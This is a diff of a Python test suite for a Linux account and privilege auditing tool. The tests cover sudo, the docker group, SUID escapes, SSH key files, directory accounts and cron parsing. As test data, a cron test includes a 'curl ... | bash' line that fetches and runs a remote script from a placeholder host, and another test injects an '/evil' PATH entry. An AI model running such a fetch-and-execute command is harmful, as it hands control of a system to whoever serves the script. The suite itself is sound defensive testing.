@@ -487,10 +487,11 @@ class Review(Tree):
         inv = self.inv(sudo=lambda name: None)
         self.assertIn("sudo_unknown", [s["code"] for s in inv["alice"]["signals"]])
 
-    def test_the_budget_stops_asking_and_says_so(self):
+    def test_sudo_that_answers_too_late_is_listed_with_how_to_check_it(self):
         with mock.patch.object(users, "SUDO_BUDGET_S", 0.0):
             inv = self.inv()
-        self.assertIn("sudo_unknown", [s["code"] for s in inv["admin1"]["signals"]])
+        sig = next(s for s in inv["admin1"]["signals"] if s["code"] == "sudo_unknown")
+        self.assertIn("sudo -l -U admin1", sig["text"])
 
     # R3 · ficheros grandes, sin cortes silenciosos
     def test_5000_accounts_and_the_docker_one_at_the_end(self):
@@ -507,12 +508,15 @@ class Review(Tree):
         self.assertEqual((inv["backdoor"]["level"], inv["backdoor"]["paths"][0]["code"]), (4, "group_docker"))
         self.assertEqual(inv["user4999"]["access"]["password"], "set")
 
-    def test_a_file_over_the_cap_is_said_not_hidden(self):
-        self.write("etc/passwd", "".join(f"{n}:x:{u}:{g}::{h}:{s}\n" for n, u, g, h, s in self.passwd) + "#" * 2000)
-        with mock.patch.object(users, "READ_CAP", 1024):
-            ctx = self.ctx()
-            users.inventory(ctx, note=False)
-        self.assertTrue(any("/etc/passwd" in p for p in ctx["problems"]), ctx["problems"])
+    def test_passwd_shadow_and_group_are_read_whole(self):
+        filler = "".join(f"# {'x' * 120}\n" for _ in range(20000))   # 2,5 MB delante: la cuenta del final cuenta
+        self.write("etc/passwd", filler + "".join(f"{n}:x:{u}:{g}::{h}:{s}\n" for n, u, g, h, s in self.passwd)
+                   + "lastone:x:1990:999::/home/lastone:/bin/bash\n")
+        self.write("etc/group", filler + "docker:x:999:\n")
+        self.write("etc/shadow", filler + "lastone:$6$x$y:20000:0:99999:7:::\n", 0o600)
+        inv = self.inv()
+        self.assertEqual((inv["lastone"]["level"], inv["lastone"]["paths"][0]["code"]), (4, "group_docker"))
+        self.assertEqual(inv["lastone"]["access"]["password"], "set")
 
     # R4 · el coste no crece con las cuentas
     def test_5000_accounts_with_units_a_big_bin_and_a_website_in_well_under_the_target(self):
@@ -643,16 +647,16 @@ class Review(Tree):
         alice = self.inv(caps={"/usr/bin/vim.basic": "cap_setuid"}, escapes=lambda path: "vim" in path)["alice"]
         self.assertEqual((alice["level"], alice["paths"][0]["code"]), (4, "caps_root"))
 
-    def test_more_sensitive_paths_and_a_cap_that_says_so(self):
+    def test_more_sensitive_paths(self):
         self.write("etc/sudo.conf", "Plugin sudoers_policy sudoers.so\n")
         os.makedirs(os.path.join(self.root, "etc/sysctl.d"), exist_ok=True)
+        for i in range(3000):
+            self.write(f"usr/sbin/t{i}", "", 0o755)
+        self.write("usr/local/sbin/last-of-all", "", 0o755)
         paths = [p for p, _st in users.sensitive_entries(self.root)]
         self.assertIn("/etc/sudo.conf", paths)
         self.assertIn("/etc/sysctl.d", paths)
-        problems = []
-        with mock.patch.object(users, "SENSITIVE_MAX", 3):
-            users.sensitive_entries(self.root, problems)
-        self.assertTrue(problems)
+        self.assertIn("/usr/local/sbin/last-of-all", paths)   # todas, también después de miles
 
     # M4 · AuthorizedKeysCommand
     def test_authorized_keys_command_lets_it_in_without_a_key_file(self):
@@ -665,18 +669,16 @@ class Review(Tree):
 
     # M5 · las cuentas de NSS
     def test_directory_accounts_are_listed_and_seen_ones_added(self):
-        import pwd
-        P = pwd.struct_passwd
-        allp = [P(("alice", "x", 1004, 1004, "", "/home/alice", "/bin/bash")),
-                P(("ana.ldap", "*", 50001, 50001, "", "/home/ana.ldap", "/bin/bash"))]
-        seen = {"luis.ldap": P(("luis.ldap", "*", 50002, 50002, "", "/home/luis.ldap", "/bin/bash"))}
-        with mock.patch("pwd.getpwall", lambda: allp), \
-                mock.patch("pwd.getpwnam", lambda n: seen[n] if n in seen else (_ for _ in ()).throw(KeyError(n))):
-            extra = users.nss_accounts({"alice"}, extra_names=["luis.ldap", "nadie"])
-        self.assertEqual([(a["name"], a["source"], a["pw"]) for a in extra],
-                         [("ana.ldap", "nss", "directory"), ("luis.ldap", "nss", "directory")])
-        acc = extra[0]
-        a = self.inv(accounts=[*users.read_passwd(self.root), acc])["ana.ldap"]
+        def getent(keys, budget):
+            rows = {"ana.ldap": ["ana.ldap", "*", "50001", "50001", "", "/home/ana.ldap", "/bin/bash"],
+                    "luis.ldap": ["luis.ldap", "*", "50002", "50002", "", "/home/luis.ldap", "/bin/bash"]}
+            if not keys:
+                return [["alice", "x", "1004", "1004", "", "/home/alice", "/bin/bash"], rows["ana.ldap"]]
+            return [rows[k] for k in keys if k in rows]
+        extra = users.nss_accounts({"alice"}, extra_names=["luis.ldap", "nadie"], getent=getent)
+        self.assertEqual([(a["name"], a["source"], a["pw"], a["seen"]) for a in extra],
+                         [("ana.ldap", "nss", "directory", False), ("luis.ldap", "nss", "directory", True)])
+        a = self.inv(accounts=[*users.read_passwd(self.root), extra[1]])["luis.ldap"]
         self.assertEqual((a["level"], a["paths"][0]["code"]), (2, "login_password"))
 
     # bajos
@@ -731,6 +733,147 @@ class Review(Tree):
             with self.assertRaises(RuntimeError):
                 users.new_account_findings(ctx_factory=broken, now=NOW)
         self.assertEqual(len(calls), 2)   # la firma no se guardó: se vuelve a mirar
+
+
+class AccountFiles(Tree):
+    """X1 (rev-013-f1b): lo que una cuenta controla se lee como root sin darle nada que ella no podría leer: sin
+    seguir sus enlaces, solo un fichero regular suyo o de root, y sin abrir nunca un FIFO o un dispositivo."""
+
+    def keys_of(self, **over):
+        return self.inv(**over)["bob"]["access"]["keys"]
+
+    def test_a_link_to_someone_elses_key_file_is_not_followed(self):
+        other_line, other_fp = key_line(b"root-key")
+        self.write("root/.ssh/authorized_keys", other_line + "\n", 0o600)
+        path = os.path.join(self.root, "home/bob/.ssh/authorized_keys")
+        os.remove(path)
+        os.symlink(os.path.join(self.root, "root/.ssh/authorized_keys"), path)
+        self.assertEqual(self.keys_of(), [])
+        self.assertNotIn(other_fp, json.dumps(self.inv()["bob"]))
+
+    def test_a_linked_ssh_folder_is_not_followed(self):
+        other_line, _fp = key_line(b"elsewhere")
+        self.write("srv/keys/authorized_keys", other_line + "\n")
+        shutil.rmtree(os.path.join(self.root, "home/bob/.ssh"))
+        os.symlink(os.path.join(self.root, "srv/keys"), os.path.join(self.root, "home/bob/.ssh"))
+        self.assertEqual(self.keys_of(), [])
+
+    def test_a_fifo_or_a_device_in_its_place_never_hangs_nor_is_opened(self):
+        """Un FIFO hace de /dev/watchdog: abrirlo de verdad lo «armaría». Ni se abre ni cuelga."""
+        import threading
+        path = os.path.join(self.root, "home/bob/.ssh/authorized_keys")
+        os.remove(path)
+        os.mkfifo(path)
+        writer_opened = threading.Event()
+
+        def writer():   # si alguien abriera el FIFO para leer, este open volvería
+            try:
+                fd = os.open(path, os.O_WRONLY)
+                writer_opened.set()
+                os.close(fd)
+            except OSError:
+                pass
+        t = threading.Thread(target=writer, daemon=True)
+        t.start()
+        out = []
+        reader = threading.Thread(target=lambda: out.append(self.keys_of()), daemon=True)
+        reader.start()
+        reader.join(10)
+        self.assertFalse(reader.is_alive(), "se colgó en el FIFO")
+        self.assertEqual(out, [[]])
+        self.assertFalse(writer_opened.wait(0.3), "el FIFO se abrió")
+        fd = os.open(path, os.O_RDONLY | os.O_NONBLOCK)   # soltar al escritor
+        os.close(fd)
+        os.symlink(path, os.path.join(self.root, "home/bob/.ssh/authorized_keys2"))   # un enlace a él, tampoco
+        self.assertEqual(self.keys_of(), [])
+
+    def test_a_key_file_of_another_account_is_ignored(self):
+        strict = (lambda st, acc: st.st_uid in (acc["uid"], 0))   # lo que vale en un servidor: suyo o de root
+        self.assertEqual(self.keys_of(owner_ok=strict), [])        # el árbol es de quien corre la suite, no de bob
+        self.assertEqual(len(self.keys_of()), 1)
+
+    def test_a_huge_key_file_is_read_whole_and_said(self):
+        line, fp = key_line(b"last")
+        self.write("home/bob/.ssh/authorized_keys", ("# relleno\n" * 150000) + line + "\n")
+        bob = self.inv()["bob"]
+        self.assertEqual([k["fingerprint"] for k in bob["access"]["keys"]], [fp])   # la del final, también
+        self.assertIn("keys_file_large", [s["code"] for s in bob["signals"]])
+
+    def test_the_report_never_opens_a_fifo_to_hash_it(self):
+        from arx.modules import report
+        fifo = os.path.join(self.root, "fifo")
+        os.mkfifo(fifo)
+        self.assertIsNone(report._sha256(fifo))
+
+
+class Minor(Tree):
+    """Los bajos de rev-013-f1b."""
+
+    def test_a_redirection_in_cron_is_not_code(self):
+        self.assertEqual(users.cron_command_paths("/opt/app/backup.sh --all > /var/log/app/backup.log 2>&1"),
+                         ["/opt/app/backup.sh"])
+        self.assertEqual(users.cron_command_paths("PATH=/x cd /srv && /usr/bin/python3 /srv/job.py </etc/in >>/tmp/o"),
+                         ["/srv", "/usr/bin/python3", "/srv/job.py"])
+        self.assertEqual(users.cron_command_paths("curl -s http://198.51.100.7/x.sh | bash"), [])
+
+    def test_sudo_is_run_by_its_absolute_path_with_a_minimal_environment(self):
+        seen = {}
+
+        def run(argv, **k):
+            seen.update(argv=argv, env=k.get("env"))
+            return type("R", (), {"stdout": "User x may run the following commands on h:\n", "stderr": "",
+                                  "returncode": 0})()
+        with mock.patch.object(users, "_tool", lambda name: "/usr/bin/sudo"), \
+                mock.patch("arx.runcmd.run", run), mock.patch.dict(os.environ, {"PATH": "/evil:/usr/bin", "X": "1"}):
+            users.sudo_list("alice")
+        self.assertEqual(seen["argv"][:2], ["/usr/bin/sudo", "-n"])
+        self.assertEqual(seen["env"], {"LC_ALL": "C", "PATH": "/usr/sbin:/usr/bin:/sbin:/bin"})
+        self.assertIsNone(users.sudo_list("-x"))
+
+    def test_a_slow_directory_does_not_hold_the_inventory(self):
+        def getent(keys, budget):
+            if not keys:   # enumerar: el directorio tarda y solo llega una parte (la corta _getent; ver abajo)
+                return [["ana", "*", "50001", "50001", "", "/home/ana", "/bin/bash"]]
+            return [["luis", "*", "50002", "50002", "", "/home/luis", "/bin/bash"]]
+        got = users.nss_accounts({"root"}, extra_names=["luis"], getent=getent)
+        self.assertEqual([(a["name"], a["seen"]) for a in got], [("ana", False), ("luis", True)])
+        t = time.monotonic()
+        out = users.bounded_map(lambda x: time.sleep(30) if x == "slow" else x, ["a", "slow", "b"], 0.5, workers=2)
+        self.assertLess(time.monotonic() - t, 2.0)
+        self.assertEqual(out, {"a": "a", "b": "b"})
+
+    def test_the_real_getent_is_cut_by_the_clock(self):
+        import subprocess
+        with mock.patch.object(users, "_tool", lambda name: "/usr/bin/getent"), \
+                mock.patch("arx.runcmd.run", side_effect=subprocess.TimeoutExpired(
+                    ["getent"], 1, output=b"ana:*:50001:50001::/home/ana:/bin/bash\npart")):
+            self.assertEqual(users._getent([], 1.0), [["ana", "*", "50001", "50001", "", "/home/ana", "/bin/bash"]])
+
+    def test_an_unseen_directory_account_home_is_not_touched(self):
+        acc = {"name": "ana", "uid": 50001, "gid": 50001, "home": "/home/bob", "shell": "/bin/bash",
+               "pw": "directory", "source": "nss", "seen": False}
+        a = self.inv(accounts=[*users.read_passwd(self.root), acc])["ana"]
+        self.assertEqual(a["access"]["keys"], [])   # el home de bob tiene llaves, pero no se mira
+
+    def test_setuid_helpers_by_design_are_not_escapes(self):
+        files = {name: self.write(f"usr/bin/{name}", "", 0o4755) for name in ("bwrap", "firejail", "helper", "find")}
+        suid = [(f"/usr/bin/{n}", os.lstat(p), "pkg") for n, p in files.items()]
+        inv = self.inv(suid=suid, escapes=lambda path: True, packaged_setuid=lambda path: path.endswith("helper"))
+        flagged = [p["evidence"]["path"] for p in inv["alice"]["paths"] if p["code"] == "suid_escape"]
+        self.assertEqual(flagged, ["/usr/bin/find"])   # bwrap y firejail lo son por diseño; helper, su paquete lo trae así
+
+    def test_the_redaction_mark_does_not_depend_on_the_language(self):
+        out = "User x may run the following commands on h:\n    (root) /usr/bin/mysql -pSuperSecreto1 db\n"
+        self.assertEqual(users.sudo_grants(out)[0]["cmd"], "/usr/bin/mysql -p**** db")
+
+    def test_an_empty_password_without_permit_empty_passwords_is_not_a_password_login(self):
+        self.write("etc/sudoers.d/96-np", "nopass ALL=(ALL) ALL\n")
+        SUDO["nopass"] = "User nopass may run the following commands on host:\n    (ALL : ALL) ALL\n"
+        self.addCleanup(SUDO.pop, "nopass", None)
+        codes = [s["code"] for s in self.inv()["nopass"]["signals"]]
+        self.assertNotIn("password_no_2fa", codes)
+        self.write("etc/ssh/sshd_config", "PasswordAuthentication yes\nPermitEmptyPasswords yes\n")
+        self.assertIn("password_no_2fa", [s["code"] for s in self.inv()["nopass"]["signals"]])
 
 
 class FakeEngine:
